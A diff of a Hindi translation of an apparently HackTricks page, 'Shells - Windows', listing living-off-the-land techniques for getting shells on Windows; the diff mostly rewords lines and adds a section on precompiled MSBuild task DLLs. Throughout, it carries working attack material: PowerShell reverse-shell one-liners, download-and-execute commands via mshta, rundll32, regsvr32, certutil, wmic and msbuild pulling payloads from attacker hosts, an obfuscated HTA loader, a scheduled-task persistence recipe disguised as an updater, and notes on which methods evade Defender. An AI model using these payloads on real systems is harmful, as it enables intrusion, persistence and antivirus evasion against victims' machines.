@@ -1,13 +1,13 @@
-# Shells - Windows
+# <span class="translation-source-anchor" id="shells---windows"></span>शेल - Windows
 
 {{#include ../../banners/hacktricks-training.md}}
 
 ## Lolbas
 
-[lolbas-project.github.io](https://lolbas-project.github.io/) Windows के लिए है, ठीक वैसे ही जैसे [https://gtfobins.github.io/](https://gtfobins.github.io/) Linux के लिए है।<sup>[[13]](#references)[[14]](#references)</sup>
-Windows प्रक्रिया सुरक्षा के लिए access tokens और privileges का उपयोग करता है, और Windows 11 में एक वैकल्पिक `sudo` कमांड भी शामिल है।<sup>[[11]](#references)[[12]](#references)</sup> यह जानना उपयोगी है कि कुछ **binaries** का उपयोग अप्रत्याशित कार्रवाइयाँ करने के लिए **कैसे** किया जा सकता है, जैसे **मनमाना कोड निष्पादित करना**।<sup>[[13]](#references)</sup>
+पृष्ठ [lolbas-project.github.io](https://lolbas-project.github.io/) Windows के लिए है, ठीक वैसे ही जैसे [https://gtfobins.github.io/](https://gtfobins.github.io/) Linux के लिए है।<sup>[[13]](#references)[[14]](#references)</sup>
+Windows प्रक्रिया सुरक्षा के लिए एक्सेस टोकन और विशेषाधिकारों का उपयोग करता है, और Windows 11 में एक वैकल्पिक `sudo` कमांड भी शामिल है।<sup>[[11]](#references)[[12]](#references)</sup> यह जानना उपयोगी है कि कुछ **बाइनरी** का अप्रत्याशित कार्रवाइयाँ करने के लिए (दुरु)पयोग **कैसे** किया जा सकता है, जैसे **मनमाना कोड निष्पादित करना**।<sup>[[13]](#references)</sup>
 
-नीचे संकलित मूल Windows reverse-shell payloads को HighOn.Coffee और PayloadsAllTheThings की cheat sheets में भी प्रलेखित किया गया है; लक्ष्य के लिए paths और installed interpreters को समायोजित करें।<sup>[[1]](#references)[[4]](#references)</sup>
+नीचे संकलित बुनियादी Windows रिवर्स-शेल पेलोड HighOn.Coffee और PayloadsAllTheThings की चीट शीट में भी दर्ज हैं; लक्ष्य के लिए पाथ और इंस्टॉल किए गए इंटरप्रेटर समायोजित करें।<sup>[[1]](#references)[[4]](#references)</sup>
 
 ## NC
 
@@ -35,7 +35,7 @@ ncat -l <PORT eg.443> --ssl
 
 ## SBD
 
-**[sbd](https://www.kali.org/tools/sbd/) एक पोर्टेबल और सुरक्षित Netcat विकल्प है**। यह Unix-जैसे सिस्टम और Win32 पर काम करता है। मज़बूत एन्क्रिप्शन, प्रोग्राम निष्पादन, अनुकूलन योग्य स्रोत पोर्ट और निरंतर पुनःकनेक्शन जैसी सुविधाओं के साथ, sbd TCP/IP संचार के लिए एक बहुमुखी समाधान प्रदान करता है। Windows उपयोगकर्ताओं के लिए, Kali Linux वितरण का sbd.exe संस्करण Netcat के एक विश्वसनीय विकल्प के रूप में इस्तेमाल किया जा सकता है।<sup>[[15]](#references)</sup>
+**[sbd](https://www.kali.org/tools/sbd/) Netcat का एक पोर्टेबल और सुरक्षित विकल्प है**। यह Unix-जैसे सिस्टम और Win32 पर काम करता है। मजबूत एन्क्रिप्शन, प्रोग्राम निष्पादन, अनुकूलन योग्य स्रोत पोर्ट और लगातार पुनःकनेक्शन जैसी सुविधाओं के साथ, sbd TCP/IP संचार के लिए एक बहुमुखी समाधान प्रदान करता है। Windows उपयोगकर्ताओं के लिए, Kali Linux वितरण का sbd.exe संस्करण Netcat के विश्वसनीय विकल्प के रूप में इस्तेमाल किया जा सकता है।<sup>[[15]](#references)</sup>
 
 ```bash
 # Victims machine
@@ -96,7 +96,7 @@ openssl s_client -quiet -connect <ATTACKER_IP>:<PORT1>|/bin/bash|openssl s_clien
 openssl.exe s_client -quiet -connect <ATTACKER_IP>:<PORT1>|cmd.exe|openssl s_client -quiet -connect <ATTACKER_IP>:<PORT2>
 ```
 
-## <span class="translation-source-anchor" id="powershell"></span>पॉवरशेल
+## Powershell
 
 ```bash
 powershell -exec bypass -c "(New-Object Net.WebClient).Proxy.Credentials=[Net.CredentialCache]::DefaultNetworkCredentials;iwr('http://10.2.0.5/shell.ps1')|iex"
@@ -106,7 +106,7 @@ echo IEX(New-Object Net.WebClient).DownloadString('http://10.10.14.13:8000/Power
 ```
 
 नेटवर्क कॉल करने वाली प्रक्रिया: **powershell.exe**\
-डिस्क पर लिखा गया पेलोड: **नहीं** (_कम-से-कम ऐसी कोई जगह नहीं मिली जिसे मैं procmon का उपयोग करके खोज पाता !_).<sup>[[5]](#references)</sup>
+डिस्क पर लिखा गया पेलोड: **नहीं** (_कम-से-कम procmon से खोजने पर कहीं नहीं मिला !_)।<sup>[[5]](#references)</sup>
 
 ```bash
 powershell -exec bypass -f \\webdavserver\folder\payload.ps1
@@ -115,7 +115,7 @@ powershell -exec bypass -f \\webdavserver\folder\payload.ps1
 नेटवर्क कॉल करने वाली प्रक्रिया: **svchost.exe**\
 डिस्क पर लिखा गया पेलोड: **WebDAV क्लाइंट का स्थानीय कैश**।<sup>[[5]](#references)</sup>
 
-**एक-लाइनर:**
+**एक-पंक्ति:**
 
 ```bash
 $client = New-Object System.Net.Sockets.TCPClient("10.10.10.10",80);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2  = $sendback + "PS " + (pwd).Path + "> ";$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()
@@ -125,7 +125,7 @@ $client = New-Object System.Net.Sockets.TCPClient("10.10.10.10",80);$stream = $c
 
 ## Mshta
 
-- [यहाँ से](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/).<sup>[[5]](#references)</sup>
+- [यहाँ से](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/)।<sup>[[5]](#references)</sup>
 
 ```bash
 mshta vbscript:Close(Execute("GetObject(""script:http://webserver/payload.sct"")"))
@@ -139,17 +139,17 @@ mshta http://webserver/payload.hta
 mshta \\webdavserver\folder\payload.hta
 ```
 
-#### <span class="translation-source-anchor" id="example-of-hta-psh-reverse-shell-use-hta-to-download-and-execute-ps-backdoor"></span>**hta-psh रिवर्स शेल का उदाहरण (PS बैकडोर डाउनलोड और निष्पादित करने के लिए hta का उपयोग करें)**
+#### <span class="translation-source-anchor" id="example-of-hta-psh-reverse-shell-use-hta-to-download-and-execute-ps-backdoor"></span>**hta-psh रिवर्स शेल का उदाहरण (hta का उपयोग करके PS बैकडोर डाउनलोड और निष्पादित करें)**
 
 ```xml
  <scRipt language="VBscRipT">CreateObject("WscrIpt.SheLL").Run "powershell -ep bypass -w hidden IEX (New-ObjEct System.Net.Webclient).DownloadString('http://119.91.129.12:8080/1.ps1')"</scRipt>
 ```
 
-**आप stager hta का उपयोग करके Koadic zombie को बहुत आसानी से डाउनलोड और execute कर सकते हैं।**<sup>[[3]](#references)</sup>
+**आप hta स्टेजर का उपयोग करके Koadic ज़ॉम्बी बहुत आसानी से डाउनलोड और निष्पादित कर सकते हैं**।<sup>[[3]](#references)</sup>
 
-#### <span class="translation-source-anchor" id="hta-example"></span>hta उदाहरण
+#### <span class="translation-source-anchor" id="hta-example"></span>hta का उदाहरण
 
-[**यहां से**](https://gist.github.com/Arno0x/91388c94313b70a9819088ddf760683f).<sup>[[7]](#references)</sup>
+[**यहाँ से**](https://gist.github.com/Arno0x/91388c94313b70a9819088ddf760683f)।<sup>[[7]](#references)</sup>
 
 ```xml
 <html>
@@ -168,7 +168,7 @@ mshta \\webdavserver\folder\payload.hta
 
 #### **mshta - sct**
 
-[**यहाँ से**](https://gist.github.com/Arno0x/e472f58f3f9c8c0c941c83c58f254e17).<sup>[[8]](#references)</sup>
+[**यहाँ से**](https://gist.github.com/Arno0x/e472f58f3f9c8c0c941c83c58f254e17)।<sup>[[8]](#references)</sup>
 
 ```xml
 <?XML version="1.0"?>
@@ -199,13 +199,13 @@ msf exploit(windows/misc/hta_server) > exploit
 Victim> mshta.exe //192.168.1.109:8080/5EEiDSd70ET0k.hta #The file name is given in the output of metasploit
 ```
 
-**डिफेंडर द्वारा पता लगाया गया**
+**Defender द्वारा पता लगाया गया**
 
 ## **Rundll32**
 
-[**Dll hello world उदाहरण**](https://github.com/carterjones/hello-world-dll)
+[**DLL का hello world उदाहरण**](https://github.com/carterjones/hello-world-dll)
 
-- [यहाँ से](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/).<sup>[[5]](#references)</sup>
+- [यहाँ से](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/)।<sup>[[5]](#references)</sup>
 
 ```bash
 rundll32 \\webdavserver\folder\payload.dll,entrypoint
@@ -215,11 +215,11 @@ rundll32 \\webdavserver\folder\payload.dll,entrypoint
 rundll32.exe javascript:"\..\mshtml,RunHTMLApplication";o=GetObject("script:http://webserver/payload.sct");window.close();
 ```
 
-**डिफेंडर द्वारा पता लगाया गया**
+**Defender द्वारा पता लगाया गया**
 
 **Rundll32 - sct**
 
-[mshta - sct](#mshta-sct) अनुभाग में दिखाए गए scriptlet का पुनः उपयोग करें; इसकी शुरुआती टिप्पणी में संबंधित `rundll32.exe` लॉन्चर शामिल है।<sup>[[8]](#references)</sup>
+[mshta - sct](#mshta-sct) सेक्शन में दिखाए गए स्क्रिप्टलेट का पुनः उपयोग करें; उसकी शुरुआती टिप्पणी में संबंधित `rundll32.exe` लॉन्चर शामिल है।<sup>[[8]](#references)</sup>
 
 #### **Rundll32 - Metasploit**
 
@@ -242,7 +242,7 @@ rundll32.exe javascript:"\..\mshtml, RunHTMLApplication ";x=new%20ActiveXObject(
 
 ## Regsvr32
 
-- [यहाँ से](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/).<sup>[[5]](#references)</sup>
+- [यहाँ से](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/)।<sup>[[5]](#references)</sup>
 
 ```bash
 regsvr32 /u /n /s /i:http://webserver/payload.sct scrobj.dll
@@ -252,14 +252,14 @@ regsvr32 /u /n /s /i:http://webserver/payload.sct scrobj.dll
 regsvr32 /u /n /s /i:\\webdavserver\folder\payload.sct scrobj.dll
 ```
 
-**डिफेंडर द्वारा पता लगाया गया**
+**Defender द्वारा पता लगाया गया**
 
-#### <span class="translation-source-anchor" id="regsvr32--arbitrary-dll-export-with-i-argument-gatekeeping--persistence"></span>Regsvr32 – /i argument के साथ arbitrary DLL export (गेटकीपिंग और persistence)
+#### <span class="translation-source-anchor" id="regsvr32--arbitrary-dll-export-with-i-argument-gatekeeping--persistence"></span>Regsvr32 – /i आर्ग्युमेंट के साथ मनमाना DLL एक्सपोर्ट (गेटकीपिंग और पर्सिस्टेंस)
 
-Remote scriptlets (`scrobj.dll`) लोड करने के अलावा, `regsvr32.exe` एक local DLL लोड करेगा और उसके `DllRegisterServer`/`DllUnregisterServer` exports को invoke करेगा। Custom loaders अक्सर signed LOLBin के साथ घुलमिलकर arbitrary code execute करने के लिए इसका दुरुपयोग करते हैं। वास्तविक घटनाओं में देखे गए tradecraft के दो नोट्स:<sup>[[6]](#references)</sup>
+रिमोट स्क्रिप्टलेट लोड करने के अलावा (`scrobj.dll`), `regsvr32.exe` स्थानीय DLL लोड करेगा और उसके `DllRegisterServer`/`DllUnregisterServer` एक्सपोर्ट को लागू करेगा। कस्टम लोडर अक्सर हस्ताक्षरित LOLBin के साथ घुल-मिलकर मनमाना कोड चलाने के लिए इसका दुरुपयोग करते हैं। वास्तविक दुनिया में देखे गए ट्रेडक्राफ्ट के दो नोट:<sup>[[6]](#references)</sup>
 
-- गेटकीपिंग argument: DLL तब तक exit हो जाता है, जब तक `/i:<arg>` के ज़रिए कोई विशिष्ट switch पास न किया जाए, उदाहरण के लिए, Chromium renderer children की नकल करने के लिए `/i:--type=renderer`। इससे अनजाने में होने वाला execution कम होता है और sandboxes के लिए काम करना कठिन हो जाता है।
-- Persistence: `regsvr32` को DLL को silent + high privileges और आवश्यक `/i` argument के साथ चलाने के लिए schedule करें, ताकि यह updater task जैसा दिखे:
+- द्वारपाल तर्क: यदि `/i:<arg>` के ज़रिए कोई विशिष्ट स्विच पास न किया जाए, तो DLL बंद हो जाती है; उदाहरण के लिए, Chromium रेंडरर चिल्ड्रन की नकल करने के लिए `/i:--type=renderer`। इससे अनजाने में निष्पादन कम होता है और सैंडबॉक्स को बाधा पहुँचती है।
+- स्थायित्व: DLL को साइलेंट मोड में, उच्च विशेषाधिकारों के साथ और आवश्यक `/i` आर्ग्युमेंट देकर चलाने के लिए `regsvr32` शेड्यूल करें, और इसे अपडेटर टास्क के रूप में छिपाएँ:
   ```powershell
   Register-ScheduledTask \
     -Action (New-ScheduledTaskAction -Execute "regsvr32" -Argument "/s /i:--type=renderer \"%APPDATA%\Microsoft\SystemCertificates\<name>.dll\"") \
@@ -270,7 +270,7 @@ Remote scriptlets (`scrobj.dll`) लोड करने के अलावा, 
     -RunLevel Highest
   ```
 
-यह भी देखें: ClickFix का clipboard‑to‑PowerShell वैरिएंट, जो एक JS loader को स्टेज करता है और बाद में `regsvr32` के साथ persistence स्थापित करता है।<sup>[[6]](#references)</sup>
+यह भी देखें: ClickFix का क्लिपबोर्ड-से-PowerShell वैरिएंट, जो JS लोडर को स्टेज करता है और बाद में `regsvr32` के साथ स्थायित्व बनाए रखता है।<sup>[[6]](#references)</sup>
 {{#ref}}
 ../../generic-methodologies-and-resources/phishing-methodology/clipboard-hijacking.md
 {{#endref}}
@@ -306,25 +306,25 @@ run
 #You will be given the command to run in the victim: regsvr32 /s /n /u /i:http://10.2.0.5:8080/82j8mC8JBblt.sct scrobj.dll
 ```
 
-**आप stager regsvr का उपयोग करके Koadic zombie को बहुत आसानी से डाउनलोड और निष्पादित कर सकते हैं**।<sup>[[3]](#references)</sup>
+**आप stager regsvr का उपयोग करके Koadic ज़ॉम्बी को बहुत आसानी से डाउनलोड और निष्पादित कर सकते हैं**।<sup>[[3]](#references)</sup>
 
 ## Certutil
 
-- [यहाँ से](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/).<sup>[[5]](#references)</sup>
+- [यहाँ से](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/)।<sup>[[5]](#references)</sup>
 
-B64dll डाउनलोड करें, उसे decode करें और निष्पादित करें।<sup>[[5]](#references)</sup>
+B64dll डाउनलोड करें, उसे डिकोड करें और निष्पादित करें।<sup>[[5]](#references)</sup>
 
 ```bash
 certutil -urlcache -split -f http://webserver/payload.b64 payload.b64 & certutil -decode payload.b64 payload.dll & C:\Windows\Microsoft.NET\Framework64\v4.0.30319\InstallUtil /logfile= /LogToConsole=false /u payload.dll
 ```
 
-एक B64exe डाउनलोड करें, उसे डिकोड करें और निष्पादित करें।<sup>[[5]](#references)</sup>
+B64exe डाउनलोड करें, उसे डिकोड करें और निष्पादित करें।<sup>[[5]](#references)</sup>
 
 ```bash
 certutil -urlcache -split -f http://webserver/payload.b64 payload.b64 & certutil -decode payload.b64 payload.exe & payload.exe
 ```
 
-**डिफेंडर द्वारा पता लगाया गया**
+**Defender द्वारा पता लगाया गया**
 
 ## **Cscript/Wscript**
 
@@ -338,7 +338,7 @@ powershell.exe -c "(New-Object System.NET.WebClient).DownloadFile('http://10.2.0
 msfvenom -p cmd/windows/reverse_powershell lhost=10.2.0.5 lport=4444 -f vbs > shell.vbs
 ```
 
-**डिफेंडर द्वारा पता लगाया गया**
+**Defender द्वारा पता लगाया गया**
 
 ## PS-Bat
 
@@ -358,7 +358,7 @@ impacket-smbserver -smb2support kali `pwd`
 \\10.8.0.3\kali\shell.bat
 ```
 
-**डिफेंडर द्वारा पता लगाया गया**
+**Defender द्वारा पता लगाया गया**
 
 ## **MSIExec**
 
@@ -369,23 +369,23 @@ msfvenom -p windows/meterpreter/reverse_tcp lhost=10.2.0.5 lport=1234 -f msi > s
 python -m SimpleHTTPServer 80
 ```
 
-पीड़ित:
+Victim:
 
 ```
 victim> msiexec /quiet /i \\10.2.0.5\kali\shell.msi
 ```
 
-**पता चला**
+**पता लगाया गया**
 
 ## **Wmic**
 
-- [यहाँ से](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/).<sup>[[5]](#references)</sup>
+- [यहाँ से](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/)।<sup>[[5]](#references)</sup>
 
 ```bash
 wmic os get /format:"https://webserver/payload.xsl"
 ```
 
-उदाहरण xsl फ़ाइल [यहाँ से](https://gist.github.com/Arno0x/fa7eb036f6f45333be2d6d2fd075d6a7).<sup>[[10]](#references)</sup>
+उदाहरण xsl फ़ाइल [यहाँ से](https://gist.github.com/Arno0x/fa7eb036f6f45333be2d6d2fd075d6a7)।<sup>[[10]](#references)</sup>
 
 ```xml
 <?xml version='1.0'?>
@@ -399,19 +399,19 @@ wmic os get /format:"https://webserver/payload.xsl"
 </stylesheet>
 ```
 
-**पता नहीं लगाया गया**
+**पता नहीं चला**
 
-**आप stager wmic का उपयोग करके Koadic zombie को बहुत आसानी से डाउनलोड और निष्पादित कर सकते हैं।**<sup>[[3]](#references)</sup>
+**आप stager wmic का इस्तेमाल करके Koadic zombie को बहुत आसानी से डाउनलोड करके चला सकते हैं**।<sup>[[3]](#references)</sup>
 
 ## Msbuild
 
-- [यहाँ से](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/).<sup>[[5]](#references)</sup>
+- [यहाँ से](https://arno0x0x.wordpress.com/2017/11/20/windows-oneliners-to-download-remote-payload-and-execute-arbitrary-code/)।<sup>[[5]](#references)</sup>
 
 ```
 cmd /V /c "set MB="C:\Windows\Microsoft.NET\Framework64\v4.0.30319\MSBuild.exe" & !MB! /noautoresponse /preprocess \\webdavserver\folder\payload.xml > payload.xml & !MB! payload.xml"
 ```
 
-यह प्रोजेक्ट MSBuildShell को ऐसे PowerShell होस्ट के रूप में वर्णित करता है जो एप्लिकेशन व्हाइटलिस्टिंग और `powershell.exe` प्रतिबंधों को बायपास कर सकता है और PowerShell-जैसा शेल प्रदान कर सकता है।<sup>[[16]](#references)</sup>\
+यह प्रोजेक्ट MSBuildShell को एक PowerShell होस्ट के रूप में दस्तावेज़ित करता है, जो एप्लिकेशन व्हाइटलिस्टिंग और `powershell.exe` प्रतिबंधों को बायपास कर सकता है और PowerShell जैसी शेल उपलब्ध कराता है।<sup>[[16]](#references)</sup>\
 बस इसे डाउनलोड करें और चलाएँ: [https://raw.githubusercontent.com/Cn33liz/MSBuildShell/master/MSBuildShell.csproj](https://raw.githubusercontent.com/Cn33liz/MSBuildShell/master/MSBuildShell.csproj)।<sup>[[16]](#references)</sup>
 
 ```
@@ -420,19 +420,45 @@ C:\Windows\Microsoft.NET\Framework\v4.0.30319\msbuild.exe MSBuildShell.csproj
 
 **पता नहीं चला**
 
-एक दुर्भावनापूर्ण C# प्रोजेक्ट [Visual Studio में खोले जाने पर MSBuild डिज़ाइन-टाइम टार्गेट भी चला सकता है](../../desktop-application-security/visual-studio-project-msbuild-execution.md), इससे पहले कि कोई स्पष्ट रूप से `MSBuild.exe` चलाए या प्रोजेक्ट बिल्ड करे।<sup>[[28]](#references)</sup>
+एक दुर्भावनापूर्ण C# प्रोजेक्ट [Visual Studio में खुलने पर MSBuild डिज़ाइन-टाइम टारगेट भी चला सकता है](../../desktop-application-security/visual-studio-project-msbuild-execution.md), इससे पहले कि कोई स्पष्ट रूप से `MSBuild.exe` चलाए या प्रोजेक्ट बनाए।<sup>[[28]](#references)</sup>
+
+### <span class="translation-source-anchor" id="precompiled-net-tasks"></span>पूर्व-संकलित .NET टास्क
+
+प्रोजेक्ट में इनलाइन C# एम्बेड करने के बजाय, `UsingTask` के साथ **पूर्व-संकलित टास्क DLL** रजिस्टर करें।<sup>[[29]](#references)</sup> संदर्भित क्लास को `Microsoft.Build.Framework.ITask` लागू करना होगा, आम तौर पर `Microsoft.Build.Utilities.Task` से इनहेरिट करके और `Execute()` को ओवरराइड करके। कोई भी .NET DLL पर्याप्त नहीं है।<sup>[[30]](#references)</sup>
+
+Netskope ने निम्न प्रोजेक्ट फ़ाइल (`NovosUpdater.csproj`) को, उपयोगकर्ता द्वारा लिखे जा सकने वाले डायरेक्टरी में रखे, नाम बदले हुए Microsoft-सिग्नेचर .NET Framework MSBuild एक्ज़ीक्यूटेबल (`NovosUpdater.exe`) और इसके टास्क DLL के साथ दस्तावेज़ित किया। टारगेट इनलाइन `CodeTaskFactory` बॉडी के बिना DLL-आधारित टास्क चलाता है।<sup>[[31]](#references)</sup>
+
+```xml
+<?xml version="1.0" encoding="utf-8"?>
+<Project DefaultTargets="Default" ToolsVersion="4.0" xmlns="http://schemas.microsoft.com/developer/msbuild/2003">
+  <UsingTask TaskName="PhoneNumbers.Internal.DelegatingHandler" AssemblyFile="PhoneNumbers.dll" Runtime="CLR4" Architecture="*" />
+  <Target Name="Default">
+    <DelegatingHandler />
+  </Target>
+</Project>
+```
+
+दस्तावेज़ित इनवोकेशन नाम बदले हुए MSBuild एक्ज़ीक्यूटेबल का उपयोग करता है:<sup>[[31]](#references)</sup>
+
+```cmd
+NovosUpdater.exe /nologo NovosUpdater.csproj /nodereuse:false
+```
+
+**असेंबली लोडिंग:** रिलेटिव `AssemblyFile` का पथ उस प्रोजेक्ट या targets फ़ाइल की डायरेक्टरी के सापेक्ष तय होता है जिसमें `UsingTask` घोषित है, **शेल की मौजूदा डायरेक्टरी के सापेक्ष नहीं**। केवल रजिस्टर करने से असेंबली लोड नहीं होती। MSBuild इसे तब लोड करता है जब टास्क पहली बार इस्तेमाल होता है।<sup>[[29]](#references)</sup>
+
+**रनटाइम और आर्किटेक्चर:** `Runtime="CLR4"` के लिए .NET Framework MSBuild आवश्यक है। `dotnet build` द्वारा उपयोग किया जाने वाला MSBuild का .NET संस्करण `CLR4` टास्क नहीं चला सकता। यदि चल रहा इंजन अनुरोधित रनटाइम या आर्किटेक्चर से मेल नहीं खाता, तो MSBuild टास्क को उसी प्रक्रिया में चलाने के बजाय अलग टास्क-होस्ट प्रक्रिया का उपयोग कर सकता है।<sup>[[29]](#references)</sup>
 
 ## **CSC**
 
-पीड़ित मशीन पर C# कोड कंपाइल करें।<sup>[[17]](#references)[[18]](#references)</sup>
+पीड़ित की मशीन पर C# कोड कंपाइल करें।<sup>[[17]](#references)[[18]](#references)</sup>
 
 ```
 C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe /unsafe /out:shell.exe shell.cs
 ```
 
-आप यहाँ से एक बुनियादी C# रिवर्स शेल डाउनलोड कर सकते हैं: [https://gist.github.com/BankSecurity/55faad0d0c4259c623147db79b2a83cc](https://gist.github.com/BankSecurity/55faad0d0c4259c623147db79b2a83cc)
+आप एक बुनियादी C# रिवर्स शेल यहाँ से डाउनलोड कर सकते हैं: [https://gist.github.com/BankSecurity/55faad0d0c4259c623147db79b2a83cc](https://gist.github.com/BankSecurity/55faad0d0c4259c623147db79b2a83cc)
 
-**डिटेक्ट नहीं हुआ**
+**पता नहीं चला**
 
 ## **Regasm/Regsvc**
 
@@ -458,7 +484,7 @@ odbcconf /s /a {regsvr \\webdavserver\folder\payload_dll.txt}
 
 [**https://gist.github.com/Arno0x/45043f0676a55baf484cbcd080bbf7c2**](https://gist.github.com/Arno0x/45043f0676a55baf484cbcd080bbf7c2).<sup>[[2]](#references)</sup>
 
-## <span class="translation-source-anchor" id="powershell-shells"></span>PowerShell शेल
+## <span class="translation-source-anchor" id="powershell-shells"></span>Powershell शेल
 
 ### PS-Nishang
 
@@ -470,7 +496,7 @@ odbcconf /s /a {regsvr \\webdavserver\folder\payload_dll.txt}
 Invoke-PowerShellTcp -Reverse -IPAddress 10.2.0.5 -Port 4444
 ```
 
-वेब सर्वर पर स्क्रिप्ट उपलब्ध कराना शुरू करें और इसे पीड़ित के सिस्टम पर चलाएँ:<sup>[[19]](#references)[[20]](#references)[[21]](#references)</sup>
+स्क्रिप्ट को वेब सर्वर पर उपलब्ध कराएँ और पीड़ित के सिस्टम पर इसे निष्पादित करें:<sup>[[19]](#references)[[20]](#references)[[21]](#references)</sup>
 
 ```
 powershell -exec bypass -c "iwr('http://10.11.0.134/shell2.ps1')|iex"
@@ -478,13 +504,13 @@ powershell -exec bypass -c "iwr('http://10.11.0.134/shell2.ps1')|iex"
 
 Defender इसे (अभी तक, 3/04/2019) दुर्भावनापूर्ण कोड के रूप में नहीं पहचानता।
 
-**TODO: अन्य nishang shells जाँचें**
+**TODO: Nishang के अन्य शेल जाँचें**
 
 ### **PS-Powercat**
 
 [**https://github.com/besimorhino/powercat**](https://github.com/besimorhino/powercat)
 
-इसे डाउनलोड करें, एक वेब सर्वर शुरू करें, listener शुरू करें, और इसे विक्टिम की मशीन पर execute करें:<sup>[[22]](#references)</sup>
+इसे डाउनलोड करें, वेब सर्वर शुरू करें, लिसनर शुरू करें और पीड़ित के सिस्टम पर इसे निष्पादित करें:<sup>[[22]](#references)</sup>
 
 ```
  powershell -exec bypass -c "iwr('http://10.2.0.5/powercat.ps1')|iex;powercat -c 10.2.0.5 -p 4444 -e cmd"
@@ -494,7 +520,7 @@ Defender इसे (अभी तक, 3/04/2019) दुर्भावनाप�
 
 **powercat द्वारा दिए गए अन्य विकल्प:**
 
-बाइंड शेल, रिवर्स शेल (TCP, UDP, DNS), पोर्ट रीडायरेक्ट, अपलोड/डाउनलोड, पेलोड जनरेट करना, फ़ाइलें सर्व करना...<sup>[[22]](#references)</sup>
+बाइंड शेल, रिवर्स शेल (TCP, UDP, DNS), पोर्ट रीडायरेक्ट, अपलोड/डाउनलोड, पेलोड जनरेट करना, फ़ाइलें उपलब्ध कराना...<sup>[[22]](#references)</sup>
 
 ```
 Serve a cmd Shell:
@@ -517,7 +543,7 @@ Start A Persistent Server That Serves a File:
 
 [https://github.com/EmpireProject/Empire](https://github.com/EmpireProject/Empire)
 
-एक PowerShell लॉन्चर बनाएँ, उसे एक फ़ाइल में सहेजें और उसे डाउनलोड करके निष्पादित करें।<sup>[[23]](#references)[[26]](#references)[[27]](#references)</sup>
+एक PowerShell लॉन्चर बनाएँ, उसे फ़ाइल में सहेजें और डाउनलोड करके निष्पादित करें।<sup>[[23]](#references)[[26]](#references)[[27]](#references)</sup>
 
 ```
 powershell -exec bypass -c "iwr('http://10.2.0.5/launcher.ps1')|iex;powercat -c 10.2.0.5 -p 4444 -e cmd"
@@ -529,7 +555,7 @@ powershell -exec bypass -c "iwr('http://10.2.0.5/launcher.ps1')|iex;powercat -c 
 
 [https://github.com/trustedsec/unicorn](https://github.com/trustedsec/unicorn)
 
-Unicorn का उपयोग करके Metasploit बैकडोर का PowerShell संस्करण बनाएँ।<sup>[[24]](#references)</sup>
+unicorn का उपयोग करके Metasploit बैकडोर का PowerShell संस्करण बनाएँ।<sup>[[24]](#references)</sup>
 
 ```
 python unicorn.py windows/meterpreter/reverse_https 10.2.0.5 443
@@ -541,7 +567,7 @@ python unicorn.py windows/meterpreter/reverse_https 10.2.0.5 443
 msfconsole -r unicorn.rc
 ```
 
-_powershell_attack.txt_ फ़ाइल उपलब्ध कराने वाला वेब सर्वर शुरू करें और पीड़ित मशीन पर इसे निष्पादित करें:<sup>[[24]](#references)</sup>
+_powershell_attack.txt_ फ़ाइल को सर्व करने वाला वेब सर्वर शुरू करें और पीड़ित मशीन पर चलाएँ:<sup>[[24]](#references)</sup>
 
 ```
 powershell -exec bypass -c "iwr('http://10.2.0.5/powershell_attack.txt')|iex"
@@ -549,11 +575,11 @@ powershell -exec bypass -c "iwr('http://10.2.0.5/powershell_attack.txt')|iex"
 
 **दुर्भावनापूर्ण कोड के रूप में पहचाना गया**
 
-## <span class="translation-source-anchor" id="more"></span>अधिक
+## <span class="translation-source-anchor" id="more"></span>और जानकारी
 
-[PS>Attack](https://github.com/jaredhaight/PSAttack) PS कंसोल, जिसमें कुछ आक्रामक PS मॉड्यूल पहले से लोड किए गए हैं (एन्क्रिप्टेड)\
+[PS>Attack](https://github.com/jaredhaight/PSAttack) कुछ आक्रामक PS मॉड्यूल पहले से लोड किए हुए (सिफ़र किए गए) PS कंसोल\
 [https://gist.github.com/NickTyrer/92344766f1d4d48b15687e5e4bf6f9](https://gist.github.com/NickTyrer/92344766f1d4d48b15687e5e4bf6f93c)[\
-[WinPWN](https://github.com/SecureThisShit/WinPwn) PS कंसोल, जिसमें कुछ आक्रामक PS मॉड्यूल और प्रॉक्सी पहचान (IEX) शामिल हैं।<sup>[[25]](#references)</sup>
+WinPWN](https://github.com/SecureThisShit/WinPwn) कुछ आक्रामक PS मॉड्यूल और प्रॉक्सी का पता लगाने की सुविधा (IEX)।<sup>[[25]](#references)</sup>
 
 ## <span class="translation-source-anchor" id="references"></span>संदर्भ
 
@@ -561,29 +587,32 @@ powershell -exec bypass -c "iwr('http://10.2.0.5/powershell_attack.txt')|iex"
 - [2] [Arno0x के GitHub Gists](https://gist.github.com/Arno0x)
 - [3] [Koadic – COM कमांड और कंट्रोल फ़्रेमवर्क](https://www.hackingarticles.in/koadic-com-command-control-framework/)
 - [4] [रिवर्स शेल चीटशीट - PayloadsAllTheThings](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)
